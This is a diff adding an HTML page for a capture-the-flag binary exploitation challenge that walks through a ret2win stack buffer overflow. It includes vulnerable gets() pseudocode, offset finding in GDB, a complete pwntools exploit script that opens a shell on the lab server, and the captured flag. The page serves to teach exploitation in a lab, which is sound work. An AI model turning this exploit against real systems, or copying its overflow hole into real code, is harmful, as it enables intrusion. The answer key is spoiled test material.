@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width,initial-scale=1.0"/>
+  <title>Stack Smash — FlagVault CTF</title>
+  <link rel="stylesheet" href="styles.css"/>
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>💥</text></svg>"/>
+</head>
+<body>
+
+<nav class="nav">
+  <a href="#" class="nav-brand">
+    <span class="bracket">[</span><span class="brand-flag">FLAG</span>VAULT<span class="bracket">]</span>
+  </a>
+  <ul class="nav-links">
+    <li><a href="#">Challenges</a></li>
+    <li><a href="#" class="active">Stack Smash</a></li>
+    <li><a href="#">Scoreboard</a></li>
+  </ul>
+  <div class="nav-status"><div class="status-dot"></div>SERVER ONLINE</div>
+</nav>
+
+<div class="page-wrap">
+
+  <header class="page-header" data-index="PWN1">
+    <div class="page-eyebrow">BINARY EXPLOITATION · CHALLENGE #PWN1</div>
+    <h1 class="page-title"><span class="hl2">Stack</span> <span class="hl">Smash</span></h1>
+    <p class="page-desc">
+      A 64-bit ELF with no stack canary, no PIE. It reads your name into a fixed-size buffer.<br/>
+      There's a <code>win()</code> function that spawns a shell — just get there.
+    </p>
+  </header>
+
+  <div class="stats-strip">
+    <div class="stat-box"><span class="stat-val">300</span><span class="stat-label">Points</span></div>
+    <div class="stat-box"><span class="stat-val red">Medium</span><span class="stat-label">Difficulty</span></div>
+    <div class="stat-box"><span class="stat-val amber">43</span><span class="stat-label">Solves</span></div>
+    <div class="stat-box"><span class="stat-val">Pwn</span><span class="stat-label">Category</span></div>
+  </div>
+
+  <!-- Connection + download row -->
+  <div class="resource-bar">
+    <div class="rb-item">
+      <span class="rb-icon">🖥️</span>
+      <code class="rb-cmd">nc challenge.flagvault.local 9001</code>
+    </div>
+    <div class="rb-sep"></div>
+    <div class="rb-item">
+      <a href="files/stack_smash" download class="btn btn-primary rb-btn">↓ Download Binary</a>
+      <span class="rb-meta">ELF 64-bit · ~8 KB</span>
+    </div>
+  </div>
+
+  <div class="ss-layout">
+
+    <!-- ══════ LEFT ══════ -->
+    <div class="ss-left">
+
+      <!-- checksec output -->
+      <div class="sec-divider"><h3>Binary Properties — checksec</h3></div>
+      <div class="checksec-card">
+        <div class="cc-bar">
+          <span class="cc-dot cc-r"></span><span class="cc-dot cc-y"></span><span class="cc-dot cc-g"></span>
+          <span class="cc-title">$ checksec --file=stack_smash</span>
+        </div>
+        <div class="cc-body">
+          <div class="cs-row">
+            <span class="cs-k">RELRO</span>
+            <span class="cs-v cs-warn">Partial RELRO</span>
+            <span class="cs-note">GOT writable — not critical for ret2win</span>
+          </div>
+          <div class="cs-row">
+            <span class="cs-k">Stack</span>
+            <span class="cs-v cs-bad">No canary found</span>
+            <span class="cs-note">✓ No stack cookie to bypass</span>
+          </div>
+          <div class="cs-row">
+            <span class="cs-k">NX</span>
+            <span class="cs-v cs-warn">NX enabled</span>
+            <span class="cs-note">Stack not executable — use ret2win not shellcode</span>
+          </div>
+          <div class="cs-row">
+            <span class="cs-k">PIE</span>
+            <span class="cs-v cs-bad">No PIE</span>
+            <span class="cs-note">✓ Binary loaded at fixed address — no ASLR on text</span>
+          </div>
+          <div class="cs-row">
+            <span class="cs-k">Arch</span>
+            <span class="cs-v cs-ok">amd64-64-little</span>
+            <span class="cs-note">64-bit x86 — 8-byte return address</span>
+          </div>
+        </div>
+      </div>
+
+      <!-- Interactive memory layout visualiser -->
+      <div class="sec-divider"><h3>Stack Layout Visualiser</h3></div>
+      <div class="mem-vis-card">
+        <div class="mv-controls">
+          <div class="mvc-group">
+            <label class="mvc-label">Buffer size (bytes)</label>
+            <div class="mvc-input-row">
+              <input class="mvc-input" id="buf-size" type="number" value="32" min="8" max="256" oninput="updateVis()"/>
+              <span class="mvc-hint">try 32 first, then find exact via GDB</span>
+            </div>
+          </div>
+          <div class="mvc-group">
+            <label class="mvc-label">Saved RBP size</label>
+            <input class="mvc-input mvc-fixed" value="8 bytes (always)" readonly/>
+          </div>
+        </div>
+
+        <div class="mem-layout" id="mem-layout"><!-- built by JS --></div>
+
+        <div class="overflow-demo">
+          <div class="od-label">// Payload builder</div>
+          <div class="od-row">
+            <span class="od-k">Padding</span>
+            <span class="od-v od-pad" id="od-pad">32 bytes of 'A'</span>
+          </div>
+          <div class="od-row">
+            <span class="od-k">+ saved RBP</span>
+            <span class="od-v od-rbp">8 bytes of 'B'</span>
+          </div>
+          <div class="od-row">
+            <span class="od-k">+ return addr</span>
+            <span class="od-v od-ret">address of win() e.g. 0x401196</span>
+          </div>
+          <div class="od-total">
+            Total payload: <span id="od-total">48 bytes</span> before the win() address
+          </div>
+        </div>
+      </div>
+
+      <!-- GDB walkthrough -->
+      <div class="sec-divider"><h3>Step-by-Step Walkthrough</h3></div>
+      <div class="walkthrough-steps">
+
+        <div class="wt-step" id="wt1">
+          <div class="wt-hdr" onclick="toggleWT(1)">
+            <div class="wt-n">01</div>
+            <div class="wt-ti"><strong>Recon — strings &amp; functions</strong><span>Find win() address and buffer location</span></div>
+            <span class="wt-tog" id="wt1-tog">▼</span>
+          </div>
+          <div class="wt-body" id="wt1-body">
+            <div class="wt-code">
+              <div class="wtc-label">// Find win() address (no PIE → fixed)</div>
+              <pre class="wtc-pre">$ nm stack_smash | grep win
+0000000000401196 T win
+
+$ objdump -d stack_smash | grep -A5 "&lt;win&gt;"
+0000000000401196 &lt;win&gt;:
+  401196: push   rbp
+  401197: mov    rbp,rsp
+  40119a: lea    rdi,[rip+0xe63]   ; "/bin/sh"
+  4011a1: call   execve</pre>
+            </div>
+            <div class="wt-code">
+              <div class="wtc-label">// Pseudocode of vulnerable function</div>
+              <pre class="wtc-pre">void vuln() {
+    char name[32];            // ← fixed-size buffer
+    printf("Enter name: ");
+    gets(name);               // ← NO bounds check!
+}
+// win() is never called by main()
+// Your job: overwrite return addr → win()</pre>
+            </div>
+          </div>
+        </div>
+
+        <div class="wt-step" id="wt2">
+          <div class="wt-hdr" onclick="toggleWT(2)">
+            <div class="wt-n">02</div>
+            <div class="wt-ti"><strong>Find the offset — cyclic pattern</strong><span>Determine exact bytes to overwrite RIP</span></div>
+            <span class="wt-tog" id="wt2-tog">▶</span>
+          </div>
+          <div class="wt-body hidden" id="wt2-body">
+            <div class="wt-code">
+              <div class="wtc-label">// Use GDB + pwntools cyclic to find offset</div>
+              <pre class="wtc-pre">$ gdb ./stack_smash
+
+(gdb) run
+Enter name: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAa
+Program received signal SIGSEGV.
+
+(gdb) info registers rsp
+rsp  0x7ffe...
+
+# Or use pwntools cyclic:
+from pwn import *
+io = process('./stack_smash')
+io.sendline(cyclic(100))
+io.wait()
+core = io.corefile
+offset = cyclic_find(core.read(core.rsp, 4))
+print(f"Offset: {offset}")   # → 40 (32 buf + 8 rbp)</pre>
+            </div>
+          </div>
+        </div>
+
+        <div class="wt-step" id="wt3">
+          <div class="wt-hdr" onclick="toggleWT(3)">
+            <div class="wt-n">03</div>
+            <div class="wt-ti"><strong>Build the exploit</strong><span>Pad to offset, overwrite return address</span></div>
+            <span class="wt-tog" id="wt3-tog">▶</span>
+          </div>
+          <div class="wt-body hidden" id="wt3-body">
+            <div class="wt-code">
+              <div class="wtc-label">// exploit.py — pwntools ret2win</div>
+              <pre class="wtc-pre"><span class="sc-kw">from</span> pwn <span class="sc-kw">import</span> *
+
+HOST   = <span class="sc-str">"challenge.flagvault.local"</span>
+PORT   = <span class="sc-num">9001</span>
+BINARY = <span class="sc-str">"./stack_smash"</span>
+
+elf    = ELF(BINARY)
+<span class="sc-comment"># context.log_level = 'debug'</span>
+
+<span class="sc-comment"># Get win() address from ELF symbol table</span>
+win_addr = elf.symbols[<span class="sc-str">'win'</span>]
+print(<span class="sc-str">f"win() @ {hex(win_addr)}"</span>)
+
+<span class="sc-comment"># Offset = buffer_size + saved_rbp = 32 + 8 = 40</span>
+OFFSET = <span class="sc-num">40</span>
+
+payload  = <span class="sc-str">b'A'</span> * OFFSET
+payload += p64(win_addr)
+
+<span class="sc-comment"># Run against remote server</span>
+io = remote(HOST, PORT)
+io.recvuntil(<span class="sc-str">b"name: "</span>)
+io.sendline(payload)
+io.interactive()   <span class="sc-comment"># drop into shell → cat flag.txt</span></pre>
+            </div>
+          </div>
+        </div>
+
+        <div class="wt-step" id="wt4">
+          <div class="wt-hdr" onclick="toggleWT(4)">
+            <div class="wt-n">04</div>
+            <div class="wt-ti"><strong>Get the flag</strong><span>Shell spawned → read flag.txt</span></div>
+            <span class="wt-tog" id="wt4-tog">▶</span>
+          </div>
+          <div class="wt-body hidden" id="wt4-body">
+            <div class="wt-code">
+              <div class="wtc-label">// Expected session</div>
+              <pre class="wtc-pre">$ python3 exploit.py
+[*] win() @ 0x401196
+[+] Opening connection to challenge.flagvault.local:9001
+[*] Switching to interactive mode
+$ id
+uid=1000(ctf) gid=1000(ctf) groups=1000(ctf)
+$ cat flag.txt
+FlagVault{r3t2w1n_cl4ss1c_st4ck_0v3rfl0w}</pre>
+            </div>
+          </div>
+        </div>
+
+      </div><!-- /walkthrough -->
+
+      <!-- Flag reveal section -->
+      <div id="flag-reveal" class="flag-reveal hidden">
+        <div class="fr-glow"></div>
+        <div class="fr-icon">💥</div>
+        <h2 class="fr-title">Shell Popped!</h2>
+        <p class="fr-sub">Buffer overflow → return address overwrite → win() → /bin/sh. Classic ret2win.</p>
+        <div class="fr-box">
+          <span class="fr-lbl">🚩 CAPTURED FLAG</span>
+          <code class="fr-val" id="fr-val"></code>
+          <button class="btn-copy-sm" onclick="copyFlag()">📋 Copy</button>
+          <div class="copy-toast hidden" id="copy-toast">✓ Copied!</div>
+        </div>
+        <div class="fr-proof">
+          <div class="fp-row"><span class="fp-k">Offset</span><span class="fp-v fp-off">40 bytes (32 buf + 8 saved RBP)</span></div>
+          <div class="fp-row"><span class="fp-k">win() addr</span><span class="fp-v fp-addr">0x401196 (fixed — no PIE)</span></div>
+          <div class="fp-row"><span class="fp-k">Payload</span><span class="fp-v fp-pay">'A'×40 + p64(0x401196)</span></div>
+        </div>
+      </div>
+
+    </div><!-- /left -->
+
+    <!-- ══════ RIGHT ══════ -->
+    <div class="ss-right">
+
+      <div class="sec-divider"><h3>Challenge Info</h3></div>
+      <div class="info-panel">
+        <div class="info-row"><span class="info-key">Binary</span><span class="tag tag-red">ELF 64-bit stripped</span></div>
+        <div class="info-row"><span class="info-key">Vuln</span><span class="tag tag-amber">Stack Buffer Overflow</span></div>
+        <div class="info-row"><span class="info-key">Goal</span><code>ret2win()</code></div>
+        <div class="info-row"><span class="info-key">Category</span><span class="tag tag-red">Binary Exploitation</span></div>
+        <div class="info-row"><span class="info-key">Points</span><span style="color:var(--accent);font-family:var(--font-hud)">300</span></div>
+      </div>
+
+      <!-- Background -->
+      <div class="sec-divider"><h3>Background</h3></div>
+      <div class="desc-block">
+        <p>When a function writes data past the end of a fixed-size stack buffer it overwrites adjacent memory — including the <strong>saved return address</strong>. When the function returns, execution jumps to whatever address you wrote there.</p>
+        <br/>
+        <p>This binary has a <code>win()</code> function that calls <code>execve("/bin/sh")</code>. It's never called normally. Your job is to overflow the buffer until you reach the saved return address, then replace it with <code>win()</code>'s address.</p>
+      </div>
+
+      <!-- Mitigations breakdown -->
+      <div class="sec-divider"><h3>Why Each Mitigation Matters</h3></div>
+      <div class="mitigation-list">
+        <div class="mit-item mit-absent">
+          <div class="mit-icon">✗</div>
+          <div class="mit-body">
+            <div class="mit-name">Stack Canary — <span class="mit-absent-tag">ABSENT</span></div>
+            <div class="mit-desc">A random value placed between buffer and return address. Would detect overwrites before the function returns. Not present here — overflow freely.</div>
+          </div>
+        </div>
+        <div class="mit-item mit-absent">
+          <div class="mit-icon">✗</div>
+          <div class="mit-body">
+            <div class="mit-name">PIE — <span class="mit-absent-tag">ABSENT</span></div>
+            <div class="mit-desc">Position Independent Executable randomises the binary's load address. Without it, <code>win()</code> is always at the same fixed address — no leaks needed.</div>
+          </div>
+        </div>
+        <div class="mit-item mit-present">
+          <div class="mit-icon">✓</div>
+          <div class="mit-body">
+            <div class="mit-name">NX — <span class="mit-present-tag">PRESENT</span></div>
+            <div class="mit-desc">Stack is non-executable. You can't inject shellcode and jump to it. But we don't need to — we're jumping to existing code (<code>win()</code>) already in the binary.</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Tools -->
+      <div class="sec-divider"><h3>Tools You'll Need</h3></div>
+      <div class="tools-list">
+        <div class="tl-item tl-best">
+          <span class="tl-name">pwntools</span>
+          <span class="tl-desc"><code>pip install pwntools</code> — ELF parsing, remote(), p64(), cyclic()</span>
+        </div>
+        <div class="tl-item">
+          <span class="tl-name">GDB + pwndbg</span>
+          <span class="tl-desc">Dynamic analysis — set breakpoints, examine stack, find offset</span>
+        </div>
+        <div class="tl-item">
+          <span class="tl-name">checksec</span>
+          <span class="tl-desc"><code>checksec --file=stack_smash</code> — confirm mitigations</span>
+        </div>
+        <div class="tl-item">
+          <span class="tl-name">nm / objdump</span>
+          <span class="tl-desc">Find win() address: <code>nm stack_smash | grep win</code></span>
+        </div>
+      </div>
+
+      <!-- Key concepts -->
+      <div class="sec-divider"><h3>Key Concepts</h3></div>
+      <div class="concepts-list">
+        <div class="cl-item"><span class="cl-icon">📍</span><div class="cl-txt"><strong>ret2win</strong> — overwrite saved RIP with address of a useful function already in the binary</div></div>
+        <div class="cl-item"><span class="cl-icon">📐</span><div class="cl-txt"><strong>Offset</strong> = buffer size + 8 (saved RBP). Use <code>cyclic()</code> to find it dynamically</div></div>
+        <div class="cl-item"><span class="cl-icon">🔢</span><div class="cl-txt"><strong>p64()</strong> packs a 64-bit address as 8 little-endian bytes for sending over the wire</div></div>
+        <div class="cl-item"><span class="cl-icon">🔒</span><div class="cl-txt"><strong>No PIE</strong> means <code>win()</code> always loads at the same address — read it once from <code>nm</code></div></div>
+      </div>
+
+      <!-- Hints -->
+      <div class="sec-divider"><h3>Hints</h3></div>
+      <div class="hints-list">
+        <div class="hint-card">
+          <div class="hint-header" onclick="toggleHint(1)">
+            <span>💡 HINT 1</span>
+            <span class="hint-cost tag tag-green">−30 pts</span>
+            <span class="hint-toggle" id="h1t">▼ Reveal</span>
+          </div>
+          <div class="hint-body hidden" id="h1b">
+            Run <code>nm stack_smash | grep win</code> to get <code>win()</code>'s exact address. Since there's no PIE the address is fixed — it's the same every run. Also run <code>checksec --file=stack_smash</code> to confirm no canary.
+          </div>
+        </div>
+        <div class="hint-card">
+          <div class="hint-header" onclick="toggleHint(2)">
+            <span>💡 HINT 2</span>
+            <span class="hint-cost tag tag-red">−60 pts</span>
+            <span class="hint-toggle" id="h2t">▼ Reveal</span>
+          </div>
+          <div class="hint-body hidden" id="h2b">
+            The offset to the saved return address is <strong>40 bytes</strong> (32-byte buffer + 8-byte saved RBP). Verify with <code>cyclic(100)</code> in pwntools + GDB. Payload = <code>b'A'*40 + p64(win_addr)</code>.
+          </div>
+        </div>
+        <div class="hint-card">
+          <div class="hint-header" onclick="toggleHint(3)">
+            <span>💡 HINT 3</span>
+            <span class="hint-cost tag tag-purple">−90 pts</span>
+            <span class="hint-toggle" id="h3t">▼ Reveal</span>
+          </div>
+          <div class="hint-body hidden" id="h3b">
+            See the <strong>Step 03 — Build the Exploit</strong> section on the left for the complete pwntools script. Run it: <code>python3 exploit.py</code>. You'll get an interactive shell — then <code>cat flag.txt</code>.
+          </div>
+        </div>
+      </div>
+
+      <!-- Submit -->
+      <div class="sec-divider"><h3>Submit Flag</h3></div>
+      <div class="flag-submit-panel">
+        <div class="form-group flag-input-wrap">
+          <span class="flag-prefix">FlagVault{</span>
+          <input class="form-control" id="flag-input" type="text"
+                 placeholder="your_flag_here" autocomplete="off"/>
+        </div>
+        <button class="btn btn-primary" onclick="submitFlag()" style="width:100%">&gt;_ SUBMIT FLAG</button>
+        <div class="submit-result" id="flag-result"></div>
+      </div>
+
+    </div><!-- /right -->
+  </div>
+</div>
+
+<footer class="footer">
+  <div class="footer-brand">FLAG<span>VAULT</span> CTF</div>
+  <div class="footer-copy">Challenge #PWN1 · Binary Exploitation · ret2win Stack Overflow</div>
+</footer>
+
+<script src="script.js"></script>
+</body>
+</html>
